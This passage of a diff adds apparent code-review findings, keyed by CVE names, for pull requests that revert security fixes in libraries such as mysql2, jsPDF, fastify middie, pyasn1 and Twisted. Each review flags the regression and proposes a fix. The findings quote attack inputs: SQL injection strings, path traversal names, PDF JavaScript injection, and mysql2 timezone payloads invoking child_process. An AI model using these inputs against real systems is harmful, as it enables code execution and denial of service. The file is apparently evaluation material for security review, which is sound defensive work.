+    "issue_content": "The removal of `sanitizeStringLiteral` for string path-leg values means member names are now appended raw. `visitJSONPath` wraps the path in a single-quoted SQL literal (`'$...'`), so a member name containing `'` ends the literal and the rest is parsed as SQL. For example, `.key(userInput)` with an input such as `a' OR 1=1 --` produces injectable SQL. Any dialect that inherits this method is affected. This change is also unrelated to the `SelectModifier` change in this PR, so it looks accidental. Restore the sanitization.\n",
+    "start_line": 1628,
+    "end_line": 1628,
+    "existing_code": "this.append(String(node.value))\n",
+    "improved_code": "this.append(\n  typeof node.value === 'string'\n    ? this.sanitizeStringLiteral(node.value)\n    : String(node.value),\n)\n"
+   }
+  ],
+  "security_concerns": "SQL injection: `visitJSONPathLeg` no longer calls `sanitizeStringLiteral` on string path-leg values. JSON path member names are written unescaped inside the single-quoted `'$...'` literal. A member name that comes from user input and contains a single quote (for example `x' OR 1=1 --`) can break out of the literal and inject arbitrary SQL."
+ },
+ "revert-cve-2026-54164-apiplatform-iri-class": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/Serializer/AbstractItemNormalizer.php\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The removed check that the resource returned by `getResourceFromIri()` is an instance of the expected resource class was an explicit type-confusion guard. Without it, a client can send an IRI of a different resource type (for example `/users/1` where a `Book` is expected) in a string payload. The wrong object is then returned and used as the denormalized result. Depending on the target property types this causes a `TypeError` (HTTP 500) or, for untyped, interface or union-typed targets, silently links or persists the wrong entity. The PR gives no reason for dropping the guard, so it should be restored.\n",
+    "start_line": 230,
+    "end_line": 230,
+    "existing_code": "return $this->iriConverter->getResourceFromIri($data, $context + ['fetch_data' => true]);\n",
+    "improved_code": "$item = $this->iriConverter->getResourceFromIri($data, $context + ['fetch_data' => true]);\n\n// Type-confusion guard: declared resource class must match the IRI's resource.\nif (!is_a($item, $resourceClass)) {\n    throw new InvalidArgumentException(\\sprintf('The iri \"%s\" does not reference the correct resource.', $data));\n}\n\nreturn $item;\n"
+   },
+   {
+    "relevant_file": "src/Serializer/AbstractItemNormalizer.php\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The relation denormalization path no longer checks that the resource resolved from the IRI matches the declared relation class (`$className`). A client can submit an IRI for an unrelated resource type as a relation value. That object is then passed on to the property accessor and assigned to the relation. This gives a `TypeError` (500) on strictly typed properties, or a wrong-type association on loosely typed ones. The same guard was removed from the top-level path, so both removals are one defect.\n",
+    "start_line": 618,
+    "end_line": 618,
+    "existing_code": "return $this->iriConverter->getResourceFromIri($value, $context + ['fetch_data' => true]);\n",
+    "improved_code": "$item = $this->iriConverter->getResourceFromIri($value, $context + ['fetch_data' => true]);\n\n// Type-confusion guard: declared relation class must match the IRI's resource.\nif (!is_a($item, $className)) {\n    throw new InvalidArgumentException(\\sprintf('The iri \"%s\" does not reference the correct resource.', $value));\n}\n\nreturn $item;\n"
+   }
+  ],
+  "security_concerns": "Type confusion / missing input validation: the PR deletes the guards in `denormalize()` and `denormalizeRelation()` that rejected IRIs resolving to a resource of a different class than the declared one. Any client that can submit an IRI string in a payload can now make the serializer return or assign an object of an unexpected resource type. For example, an IRI of a more privileged or unrelated resource can be put in a relation field. Impact ranges from unhandled `TypeError`s (500 responses) to wrong-entity associations on untyped, interface or union-typed properties.\n"
+ },
+ "revert-cve-2026-59886-pyasn1-real-division": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "pyasn1/type/univ.py\n",
+    "issue_header": "DoS Regression\n",
+    "issue_content": "The rewritten `Real.__float__` drops three safeguards that were there before: the zero-mantissa shortcut, the `math.ldexp` path for base 2, and the `max_10_exp` check before `pow()`. It now always evaluates `pow(base, exponent)` on arbitrary integers. The BER decoder can produce a base-2 `Real` with an arbitrarily large exponent. A crafted REAL with a huge exponent, even with a zero mantissa, then makes any later `float()`, `int()`, `abs()` or comparison on it allocate a gigantic integer and hang or exhaust memory. The removed code explicitly guarded against this (\"refuse to materialize astronomically large integers via pow()\").\n\nCorrectness also regresses for base 2 with a large negative exponent. `pow(2, -1100)` underflows to `0.0`, so `Real((1 << 100, 2, -1100))` now returns `0.0` instead of about 9.3e-302. `ldexp` handled this correctly.\n",
+    "start_line": 1493,
+    "end_line": 1496,
+    "existing_code": "else:\n    return float(\n        self._value[0] * pow(self._value[1], self._value[2])\n    )\n",
+    "improved_code": "mantissa, base, exponent = self._value\nif not mantissa:\n    return 0.0\nif base == 2:\n    return math.ldexp(float(mantissa), exponent)\n# base is 10 (prettyIn() rejects everything else)\nif exponent > sys.float_info.max_10_exp:\n    raise OverflowError('Real value too large to convert to float')\nreturn float(mantissa * pow(base, exponent))\n"
+   },
+   {
+    "relevant_file": "pyasn1/type/univ.py\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`m /= 10` in `__normalizeBase10` is true division. On Python 3 it turns the integer mantissa into a float. A base-10 `Real` such as `(10**400, 10, 0)` raises `OverflowError`, because the quotient is too large for a float. Mantissas above 2**53 silently lose precision when divided. The normalized tuple also now carries a float mantissa instead of an int, which later encoding or comparison code does not expect. The original `//=` is the correct integer division here.\n",
+    "start_line": 1365,
+    "end_line": 1365,
+    "existing_code": "m /= 10\n",
+    "improved_code": "m //= 10\n"
+   }
+  ],
+  "security_concerns": "Denial of service: the new `Real.__float__` removes the exponent guard and the `ldexp` path, and always computes `pow(base, exponent)`. A BER-encoded REAL with a very large binary exponent (for example 2**30 or more, or a long multi-byte exponent field) sent by an untrusted peer makes the next `float()`, `int()` or `abs()` call on the decoded value consume huge CPU and memory.\n"
+ },
+ "revert-cve-2026-39859-liquidjs-root-containment": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/fs/loader.ts\n",
+    "issue_header": "Path Traversal\n",
+    "issue_content": "The root-containment check is now skipped when `type` is `LookupType.Root`. Before this change every lookup had to resolve inside one of the configured directories. Now `renderFile`/`parseFile` (and the sync variants) resolve a name such as `../../outside/file` or an absolute path to any existing file outside `root`. This matters when an application passes user-influenced template names to those APIs: a request that was rejected before can now read an arbitrary file. The PR gives no rationale for dropping the check, so keep it for all lookup types unless the removal is deliberate and documented.\n",
+    "start_line": 46,
+    "end_line": 54,
+    "existing_code": "const enforceRoot = type !== LookupType.Root\nfor (const filepath of this.candidates(file, dirs, currentFile)) {\n  if (enforceRoot) {\n    let allowed = false\n    for (const dir of dirs) {\n      if (yield this.contains(!!sync, dir, filepath)) { allowed = true; break }\n    }\n    if (!allowed) continue\n  }\n",
+    "improved_code": "for (const filepath of this.candidates(file, dirs, currentFile)) {\n  let allowed = false\n  for (const dir of dirs) {\n    if (yield this.contains(!!sync, dir, filepath)) { allowed = true; break }\n  }\n  if (!allowed) continue\n"
+   }
+  ],
+  "security_concerns": "Path traversal: the directory-containment check in `Loader.lookup` is no longer applied for `LookupType.Root`. If an application passes user-controlled file names to `renderFile`, `renderFileSync` or `parseFile`, input like `../../etc/secret.liquid` or an absolute path can now escape the configured `root` directories and be read and rendered. Partials and layouts remain protected."
+ },
+ "revert-cve-2026-31899-cairosvg-reference-count": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "cairosvg/defs.py\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "This PR removes the `reference_count` guard from `use()`, along with its `self.reference_count = 0` initialization in `Surface.__init__` (`cairosvg/surface.py`). That guard aborted rendering after 100 000 referenced elements for non-`unsafe` trees. Without it, nothing limits nested `<use>` expansion. A small untrusted SVG where each group holds ten `<use>` elements pointing at the next group, nested six or seven levels deep, forces millions of renders. This is the classic \"billion laughs\" case. It exhausts CPU and memory in any service that renders user-supplied SVGs. The PR description (\"Update service code\") does not explain why a safeguard is being dropped. If the removal is not intentional, restore the check and the counter initialization.\n",
+    "start_line": 336,
+    "end_line": 337,
+    "existing_code": "\"\"\"Draw the content of another SVG node.\"\"\"\nsurface.context.save()\n",
+    "improved_code": "\"\"\"Draw the content of another SVG node.\"\"\"\nsurface.reference_count += 1\nif not node.unsafe and surface.reference_count > 100_000:\n    raise ValueError('Abort rendering: more than 100 000 referenced elements')\nsurface.context.save()\n"
+   },
+   {
+    "relevant_file": "cairosvg/path.py\n",
+    "issue_header": "Behavior Change\n",
+    "issue_content": "The rewrite is not equivalent when the segment length is exactly zero. The old code gave `-pi / 2` for `size(...) > 0` being false, which includes zero. `copysign(pi / 2, 0.0)` now gives `+pi / 2`. A zero-length vertical segment such as `v 0`, or `V` to the current y, therefore gets a vertex angle flipped by 180 degrees. This changes `marker-start`, `marker-mid` and `marker-end` orientation with `orient=\"auto\"` on such degenerate segments. The same pattern is in the `V` branch (`copysign(pi / 2, size(surface, y, 'y') - old_y)`). The impact is minor, but a refactor should not alter output.\n",
+    "start_line": 426,
+    "end_line": 426,
+    "existing_code": "angle = copysign(pi / 2, size(surface, y, 'y'))\n",
+    "improved_code": "angle = pi / 2 if size(surface, y, 'y') > 0 else -pi / 2\n"
+   }
+  ],
+  "security_concerns": "Denial of service: the removed `reference_count` check in `use()` was the only limit on nested `<use>` expansion for untrusted (non-`unsafe`) SVG input. A crafted SVG with exponentially nested `<use>` references (billion-laughs style) can now consume unbounded CPU and memory during rendering, so a service that renders user-supplied SVGs could be taken down."
+ },
+ "revert-cve-2026-2880-fastify-middie-normalize": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "lib/engine.js\n",
+    "issue_header": "Middleware Bypass\n",
+    "issue_content": "Middleware matching no longer follows Fastify's router normalization. The PR removes `normalizePathForMatching` and the `ignoreDuplicateSlashes`, `useSemicolonDelimiter` and `ignoreTrailingSlash` plumbing from `index.js`. The path-scoped regexp is now run against `FindMyWay.sanitizeUrlPath(url)` with no slash or semicolon handling. This only affects apps that enable those router options. In those apps Fastify's router still normalizes the URL and serves the route, but the middleware regexp no longer matches. For example, with `ignoreDuplicateSlashes: true`, a request to `//admin/x` is routed to `/admin/x`, but a middleware registered with `use('/admin', auth)` is skipped. With `useSemicolonDelimiter: true`, `/admin;a=1` is routed to `/admin` but does not match the `/admin` prefix regexp. Authentication, authorization or rate-limiting middleware can be silently bypassed, and the options are silently ignored.\n",
+    "start_line": 102,
+    "end_line": 103
+   },
+   {
+    "relevant_file": "lib/engine.js\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "The prefix is matched against the decoded path (`decodedUrl`), but it is then removed from the raw `req.url` with `replace(result[0], '')`. If the request URL percent-encodes characters in the mount prefix, the decoded match is not found in the raw URL. For example, `/%66oo/bar` with `use('/foo', fn)` matches, but `req.url` stays `/%66oo/bar` instead of `/bar`. The handler then sees the unstripped path. `String.replace` also removes the first occurrence anywhere in the string, so `/%66oo/foo` becomes `/%66oo`. This is a narrow case (encoded characters in the matched prefix). The removed code did the replace on the same decoded form it matched against, so the two stayed consistent.\n",
+    "start_line": 105,
+    "end_line": 105
+   }
+  ],
+  "security_concerns": "Authorization bypass: when an app sets `routerOptions.ignoreDuplicateSlashes` or `routerOptions.useSemicolonDelimiter`, Fastify normalizes the URL for routing, but this PR removes the matching normalization for middleware. A request such as `//admin/secret` or `/admin;x=1` still reaches the route, while middleware registered with `use('/admin', ...)` (auth, ACL, IP filters) does not run. This reintroduces a path-normalization mismatch between the router and the middleware layer."
+ },
+ "revert-cve-2023-50944-airflow-dag-code": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "airflow/api_connexion/endpoints/dag_source_endpoint.py\n",
+    "issue_header": "Authorization Bypass\n",
+    "issue_content": "The per-file DAG permission check was removed. The endpoint now relies only on `requires_access_dag(\"GET\", DagAccessEntity.CODE)`, which is not scoped to a `dag_id`. The deleted code compared the DAGs defined in the file against `get_readable_dags()` and raised `PermissionDenied` if any was not readable. A user with read access to only some DAGs can now take a `file_token` from a DAG they may read and fetch the full source of a file that also defines DAGs they must not see. Restore the check, which needs `session`, `DagModel`, `get_readable_dags` and `PermissionDenied` again.\n",
+    "start_line": 37,
+    "end_line": 38
+   },
+   {
+    "relevant_file": "dev/breeze/src/airflow_breeze/commands/release_management_commands.py\n",
+    "issue_header": "Behavior Regression\n",
+    "issue_content": "Removing `--suffix` changes the fallback suffix from `rc1` to an empty string. Without `--only-available-in-dist`, no package is found in dist, so `package_suffix` is empty. Every `ProviderPRInfo.suffix` is then `\"\"`, and the generated issue content most likely refers to final versions (for example `1.2.3`) instead of the release candidates to test (`1.2.3rc1`). Anyone or any script that still passes `--suffix` will now fail with \"No such option\". If dropping the option is intended, keep a sensible default for the RC suffix.\n",
+    "start_line": 1694,
+    "end_line": 1694,
+    "existing_code": "suffix=package_suffix if package_suffix else \"\",\n",
+    "improved_code": "suffix=package_suffix if package_suffix else \"rc1\",\n"
+   },
+   {
+    "relevant_file": "dev/breeze/src/airflow_breeze/commands/release_management_commands.py\n",
+    "issue_header": "URL Length Limit\n",
+    "issue_content": "`create_github_issue_url` puts the whole issue body, including every PR line and the user list, into a query string. For a typical providers wave the percent-encoded body is tens of kilobytes. GitHub rejects very long URLs (roughly 8 KB), and terminals and browsers also struggle with them. The prefill link will often fail for exactly the large releases it is meant for. Consider checking the URL length and warning, or truncating the body and telling the user to paste the rest.\n",
+    "start_line": 1587,
+    "end_line": 1590
+   }
+  ],
+  "security_concerns": "Missing authorization check: `get_dag_source` no longer verifies that the user can read all DAGs defined in the requested file. Only the generic `requires_access_dag(\"GET\", DagAccessEntity.CODE)` decorator remains, with no `dag_id`. A user with access to a subset of DAGs can read the source code of other DAGs that live in the same file by using a file token obtained for a DAG they are allowed to see. This exposes code the user was not granted access to, including any secrets or internal logic embedded in it.\n"
+ },
+ "revert-cve-2026-25940-jspdf-acroform-state": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "src/modules/acroform.js\n",
+    "issue_header": "PDF Injection\n",
+    "issue_content": "The `appearanceState` setter now concatenates the raw value into the PDF name (`\"/\" + value`) with no `pdfEscapeName` call and no coercion. If an application passes user-controlled text, for example `field.appearanceState = \"Off /AA << /S /JavaScript /JS (...) >>\"`, the extra keys are written into the field dictionary of the generated PDF. `null`/`undefined` also become `/null`/`/undefined`, and a value that already starts with `/` gets a doubled slash. This removes the escaping that previously protected the output.\n",
+    "start_line": 2316,
+    "end_line": 2316,
+    "existing_code": "_AS = \"/\" + value;\n",
+    "improved_code": "var name = value === undefined || value === null ? \"\" : value.toString();\nif (name.substr(0, 1) === \"/\") {\n  name = name.substr(1);\n}\n_AS = \"/\" + pdfEscapeName(name);\n"
+   },
+   {
+    "relevant_file": "src/modules/acroform.js\n",
+    "issue_header": "PDF Injection\n",
+    "issue_content": "The `AcroFormChildClass` `AS` setter stores the value as-is. The old code stripped a leading `/`, escaped the name with `pdfEscapeName` and added the `/` prefix. Now `AS = \"Off\"` is serialized as `/AS Off`, which is not a valid PDF name, and a value containing delimiters or whitespace is written unescaped into the field dictionary, so a caller-controlled string can inject arbitrary keys. Setting `AS` to `undefined` or `null` also makes the `appearanceState` getter throw a `TypeError` on `_AS.substr`.\n",
+    "start_line": 2299,
+    "end_line": 2299,
+    "existing_code": "_AS = value;\n",
+    "improved_code": "var name = value === undefined || value === null ? \"\" : value.toString();\nif (name.substr(0, 1) === \"/\") {\n  name = name.substr(1);\n}\n_AS = \"/\" + pdfEscapeName(name);\n"
+   },
+   {
+    "relevant_file": "src/modules/acroform.js\n",
+    "issue_header": "PDF Injection\n",
+    "issue_content": "The `AcroFormButton` `AS` setter has the same regression. The value is no longer normalized to a `/Name` or escaped with `pdfEscapeName`. A name without a leading slash produces an invalid `/AS` entry, and untrusted text containing PDF delimiters can add arbitrary entries to the button's dictionary.\n",
+    "start_line": 2146,
+    "end_line": 2146,
+    "existing_code": "_AS = value;\n",
+    "improved_code": "var name = value === undefined || value === null ? \"\" : value.toString();\nif (name.substr(0, 1) === \"/\") {\n  name = name.substr(1);\n}\n_AS = \"/\" + pdfEscapeName(name);\n"
+   },
+   {
+    "relevant_file": "src/modules/fileloading.js\n",
+    "issue_header": "Allowlist Bypass\n",
+    "issue_content": "The trailing-separator check only tests `path.sep`. On Windows `path.sep` is `\\`, so the common forward-slash pattern `\"./fonts/*\"` is not recognized as a directory prefix. `resolved` then stays `C:\\app\\fonts` without a trailing separator, and `url.startsWith(resolved)` also allows sibling paths such as `C:\\app\\fonts-private\\secret.ttf`. This widens the allowlist beyond the intended directory, on Windows only.\n",
+    "start_line": 160,
+    "end_line": 160,
+    "existing_code": "if (fixedPart.endsWith(path.sep) && !resolved.endsWith(path.sep)) {\n",
+    "improved_code": "if ((fixedPart.endsWith(path.sep) || fixedPart.endsWith(\"/\")) && !resolved.endsWith(path.sep)) {\n"
+   },
+   {
+    "relevant_file": "src/modules/fileloading.js\n",
+    "issue_header": "Possible Bug\n",
+    "issue_content": "`url` is canonicalized with `fs.realpathSync`, but the `allowFsRead` entries are only passed through `path.resolve`. If an allowed entry goes through a symlink (for example `/tmp/...` on macOS, which resolves to `/private/tmp/...`, or a symlinked deploy directory), neither the exact match nor the `startsWith` prefix match can succeed. Reads of files that are explicitly allowed are then rejected with \"Permission denied\". This fails closed, so it is not a security hole, but it breaks valid configurations. Resolve the allowed entry (or its fixed prefix) with `realpathSync` before comparing.\n",
+    "start_line": 165,
+    "end_line": 165
+   }
+  ],
+  "security_concerns": "PDF injection: the `AS` setters (`AcroFormButton`, `AcroFormChildClass`) and the `appearanceState` setter no longer escape the value with `pdfEscapeName`. Unescaped user-controlled text, for example `\"Off /AA << /S /JavaScript ... >>\"`, is written straight into the generated PDF's field dictionary. It can add arbitrary entries such as JavaScript or action dictionaries."
+ },
+ "revert-cve-2026-90711-proxy-addr-mapped-ipv6": {
+  "estimated_effort_to_review_[1-5]": 3,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "index.js\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The guard that stopped IPv4 candidates from matching IPv6 subnets is removed from `trustMulti`. The trigger is narrow: a trust list containing an IPv6 subnet that covers the `::ffff:0:0/96` range without being a mapped /96-or-longer range. Examples are `::/64`, or an IPv4-mapped CIDR written with an IPv4-style prefix such as `::ffff:10.0.0.0/8`, which is effectively `::/8`. In that case every IPv4 client is converted to `::ffff:a.b.c.d` and matches the subnet, so it is treated as a trusted proxy and can spoof `X-Forwarded-For` and therefore `req.ip`. The removed check made this misconfiguration fail closed. `trustSingle` has the same removal.\n",
+    "start_line": 275,
+    "end_line": 275,
+    "existing_code": "if (!ipconv) {\n",
+    "improved_code": "if (subnetkind !== 'ipv4' && !(subnetrange >= 96 && subnetip.isIPv4MappedAddress())) {\n  // IPv6 subnet only spans IPv4 when it is a mapped subnet whose\n  // prefix covers the ::ffff: marker; otherwise it must not match IPv4\n  continue\n}\n\nif (!ipconv) {\n"
+   },
+   {
+    "relevant_file": "index.js\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "The branch that rejected native IPv6 candidates against IPv4-mapped subnets is removed from `trustMulti`. Native IPv6 candidates now go through the same-family match against such subnets. With a mapped CIDR whose prefix is shorter than 96 (for example `::ffff:10.0.0.0/8`, effectively `::/8`), unrelated native addresses such as `::1` or `::2` match and are trusted. This only occurs with that kind of trust entry, but the deleted `else if` existed to prevent it.\n",
+    "start_line": 283,
+    "end_line": 283,
+    "existing_code": "}\n",
+    "improved_code": "} else if (kind === 'ipv6' && subnetip.isIPv4MappedAddress()) {\n  // A native IPv6 candidate cannot match an IPv4-mapped subnet\n  continue\n}\n"
+   },
+   {
+    "relevant_file": "index.js\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "IPv4-mapped IPv6 candidates (`::ffff:a.b.c.d`, as seen on dual-stack sockets) are no longer canonicalized to IPv4 in `trustMulti`. Such a candidate has `kind === 'ipv6'`, so against an IPv6 subnet it takes the same-family path and is matched directly, skipping the cross-family checks. Any guard in the cross-family branch can therefore be bypassed by a mapped address, for example `::ffff:203.0.113.5` matching `::/64`. The canonicalization has to be restored together with the guards, because restoring the guards alone would not cover mapped candidates. `trustSingle` has the same removal.\n",
+    "start_line": 258,
+    "end_line": 259,
+    "existing_code": "var ip = parseip(addr)\nvar ipconv\n",
+    "improved_code": "var ip = parseip(addr)\n\nif (ip.kind() === 'ipv6' && ip.isIPv4MappedAddress()) {\n  // Canonicalize IPv4-mapped candidates to IPv4 so a mapped address\n  // cannot bypass the cross-family guard via the same-family path\n  ip = ip.toIPv4Address()\n}\n\nvar ipconv\n"
+   },
+   {
+    "relevant_file": "index.js\n",
+    "issue_header": "Security Regression\n",
+    "issue_content": "`trustSingle` (used when `trust proxy` is a single subnet) has all three hardening blocks removed: the mapped-candidate canonicalization, the check that an IPv6 subnet only spans IPv4 when it is a mapped range with prefix >= 96, and the rejection of native IPv6 candidates against mapped subnets. With a single entry such as `::ffff:10.0.0.0/8` or `::/64`, every IPv4 client is converted to its mapped form and matches, so it is trusted as a proxy and can control `X-Forwarded-For`. The three blocks should be restored together, or their removal should be justified and covered by tests, since the PR title and description give no indication that security checks are being dropped.\n",
+    "start_line": 310,
+    "end_line": 323
+   }
+  ],
+  "security_concerns": "Trusted-proxy bypass: removing the IPv4/IPv6 cross-family guards and the IPv4-mapped canonicalization from `trustMulti` and `trustSingle` makes every IPv4 client match a `trust proxy` entry that is an IPv6 subnet with a prefix of 80 bits or shorter, such as `::/64` or a mis-written `::ffff:10.0.0.0/8`. A client treated as a trusted proxy controls `X-Forwarded-For`, and therefore `req.ip`, which allows spoofing of IP-based allowlists, rate limits and audit logs. The trigger needs such a trust entry, but the removed code made that misconfiguration fail closed."
+ },
+ "revert-cve-2024-21511-mysql2-timezone-injection": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "lib/parsers/binary_parser.js\n",
+    "issue_header": "Code Injection\n",
+    "issue_content": "`timezone` is interpolated into the generated parser source without escaping (the PR removes `helpers.srcEscape`). The source is compiled into a function at runtime. `timezone` comes from the connection or query options. If any part of it is attacker-influenced, a value containing a quote, for example `'); require('child_process').execSync('...'); //`, breaks out of the string literal and runs arbitrary code in the application process the first time a DATE, DATETIME or TIMESTAMP column is parsed with the binary protocol (prepared statements). Keep the escaping.\n",
+    "start_line": 47,
+    "end_line": 47,
+    "existing_code": "return `packet.readDateTime('${timezone}');`;\n",
+    "improved_code": "return `packet.readDateTime(${helpers.srcEscape(timezone)});`;\n"
+   },
+   {
+    "relevant_file": "lib/parsers/text_parser.js\n",
+    "issue_header": "Code Injection\n",
+    "issue_content": "For DATE columns, `timezone` is placed inside a single-quoted literal in the generated parser code without `helpers.srcEscape`. A `timezone` option containing `'` can terminate the literal and inject arbitrary JavaScript into the compiled row parser. This runs on the first text-protocol query that returns a DATE column. This is exploitable whenever the timezone value is not fully trusted.\n",
+    "start_line": 51,
+    "end_line": 51,
+    "existing_code": "return `packet.parseDate('${timezone}')`;\n",
+    "improved_code": "return `packet.parseDate(${helpers.srcEscape(timezone)})`;\n"
+   },
+   {
+    "relevant_file": "lib/parsers/text_parser.js\n",
+    "issue_header": "Code Injection\n",
+    "issue_content": "The same unescaped `timezone` interpolation was introduced for DATETIME and TIMESTAMP columns. A crafted `timezone` value breaks out of the string literal and executes as code in the generated parser, so it needs the same `helpers.srcEscape` call.\n",
+    "start_line": 57,
+    "end_line": 57,
+    "existing_code": "return `packet.parseDateTime('${timezone}')`;\n",
+    "improved_code": "return `packet.parseDateTime(${helpers.srcEscape(timezone)})`;\n"
+   },
+   {
+    "relevant_file": "lib/parsers/binary_parser.js\n",
+    "issue_header": "Hardening Regression\n",
+    "issue_content": "`field.decimals` comes from server-sent column metadata and is now inserted into the generated code without the previous `parseInt(..., 10)` coercion. It is normally a small integer. The coercion guaranteed the generated expression stayed numeric even if the field metadata is unexpected or malformed, for example from a rogue server. Dropping it removes that guard for no benefit.\n",
+    "start_line": 45,
+    "end_line": 45,
+    "existing_code": "return `packet.readDateTimeString(${field.decimals});`;\n",
+    "improved_code": "return `packet.readDateTimeString(${parseInt(field.decimals, 10)});`;\n"
+   }
+  ],
+  "security_concerns": "Code injection: the generated row-parser source now embeds `timezone` as `'${timezone}'` in `lib/parsers/binary_parser.js` (`readDateTime`) and `lib/parsers/text_parser.js` (`parseDate`, `parseDateTime`) without `helpers.srcEscape`. The parser source is compiled and executed at runtime. A `timezone` value containing a single quote, for example `'); process.exit(); //`, can inject and run arbitrary JavaScript in the Node.js process whenever the option is influenced by untrusted input. `field.decimals` is also interpolated without `parseInt`, which weakens the same defense for server-supplied column metadata.\n"
+ },
+ "revert-cve-2026-42304-twisted-dns-name-loop": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "twisted/names/dns.py\n",
+    "issue_header": "Infinite Loop (DoS)\n",
+    "issue_content": "The `visited` set and the `ValueError(\"Compression loop in encoded name\")` check were removed, so `Name.decode` no longer detects circular compression pointers. A crafted DNS message whose pointer targets itself (for example bytes `\\xc0\\x00` at offset 0) or two pointers that target each other makes the `while 1` loop `seek` back forever. It never reaches a zero length byte and never raises `EOFError`, because it keeps re-reading the same bytes. Any code that decodes untrusted DNS messages (resolver, server, `Message.fromStr`) can be hung with one small packet, which pins a CPU and blocks the reactor thread. The PR also removes the `@raise ValueError` docstring entry, so the loop protection is dropped from the documented contract as well. Any existing test that expects `ValueError` for a compression loop would now hang instead of fail. Restore the loop detection and the docstring entry.\n",
+    "start_line": 344,
+    "end_line": 350
+   }
+  ],
+  "security_concerns": "Denial of service: removing the compression-loop check in `Name.decode` lets a malicious DNS packet with a self-referencing or cyclic compression pointer put the decoder into an infinite loop. A remote, unauthenticated attacker can hang a resolver or DNS server (CPU exhaustion, blocked reactor) with a single crafted message, for example a name made of the two bytes `\\xc0\\x00` at offset 0.\n"
+ },
+ "revert-cve-2025-66030-forge-oid-truncation": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "lib/asn1.js\n",
+    "issue_header": "Integer Overflow\n",
+    "issue_content": "`derToOid` now builds each arc with `value << 7`, which is a 32-bit signed operation, and the guard that rejected oversized arcs was removed. Any arc of roughly 2^25 or more wraps silently or turns negative. For example, an arc of 2^32+19 decodes as `19`, and an arc of 2^31 decodes as `-2147483648`. A crafted certificate or DER blob can therefore carry an OID that decodes to a different, trusted OID, which can bypass OID-based checks. Use multiplication again and throw when the value is too large for a safe shift.\n",
+    "start_line": 822,
+    "end_line": 822,
+    "existing_code": "value = value << 7;\n",
+    "improved_code": "// error if 7b shift would exceed Number.MAX_SAFE_INTEGER\nif(value > 0x3fffffffffff) {\n  throw new Error('OID value too large; max is 53-bits.');\n}\nvalue = value * 128;\n"
+   },
+   {
+    "relevant_file": "lib/asn1.js\n",
+    "issue_header": "Silent Truncation\n",
+    "issue_content": "The check that rejected arcs above 32 bits was removed from `oidToDer`, but the encoding loop still uses `& 0x7F` and `>>> 7`, which work on 32-bit integers. An arc such as `4294967297` is silently encoded as `1`, so `oidToDer` returns DER for a different OID than the one requested instead of failing. Restore the guard after parsing the arc.\n",
+    "start_line": 775,
+    "end_line": 775,
+    "existing_code": "value = parseInt(values[i], 10);\n",
+    "improved_code": "value = parseInt(values[i], 10);\nif(value > 0xffffffff) {\n  throw new Error('OID value too large; max is 32-bits.');\n}\n"
+   }
+  ],
+  "security_concerns": "OID integer overflow / confusion: `derToOid` decodes arcs with a 32-bit signed shift and no longer rejects oversized arcs. An attacker-supplied certificate or ASN.1 structure can use an arc of 2^32 or more that wraps to a small value, such as `2^32+19` decoding as `19`. The resulting OID can then match a different, trusted OID in code that dispatches on OID strings (extensions, algorithm identifiers, policies). `oidToDer` has a similar silent truncation of arcs above 32 bits."
+ },
+ "revert-cve-2026-103001-pyjwt-merge-options": {
+  "estimated_effort_to_review_[1-5]": 2,
+  "relevant_tests": "No\n",
+  "key_issues_to_review": [
+   {
+    "relevant_file": "jwt/api_jwt.py\n",
+    "issue_header": "Input Mutation\n",
+    "issue_content": "`_merge_options` now writes the `verify_*` defaults straight into the caller's `options` dict instead of a copy. This only happens when `verify_signature` is False, but the caller's dict is then changed permanently. If the dict is reused (for example `opts = {\"verify_signature\": False}` for one call, then `opts[\"verify_signature\"] = True` for the next), the leftover `verify_exp`, `verify_aud`, `verify_iss` and similar entries stay False and silently turn off claim validation. Expired or wrong-audience tokens are then accepted. A shared module-level options dict gets polluted in the same way. The removed `dict(options)` copy was what prevented this.\n",
+    "start_line": 80,
+    "end_line": 88,
+    "existing_code": "if not options.get(\"verify_signature\", True):\n    options[\"verify_exp\"] = options.get(\"verify_exp\", False)\n    options[\"verify_nbf\"] = options.get(\"verify_nbf\", False)\n    options[\"verify_iat\"] = options.get(\"verify_iat\", False)\n    options[\"verify_aud\"] = options.get(\"verify_aud\", False)\n    options[\"verify_iss\"] = options.get(\"verify_iss\", False)\n    options[\"verify_sub\"] = options.get(\"verify_sub\", False)\n    options[\"verify_jti\"] = options.get(\"verify_jti\", False)\nreturn {**self.options, **options}\n",
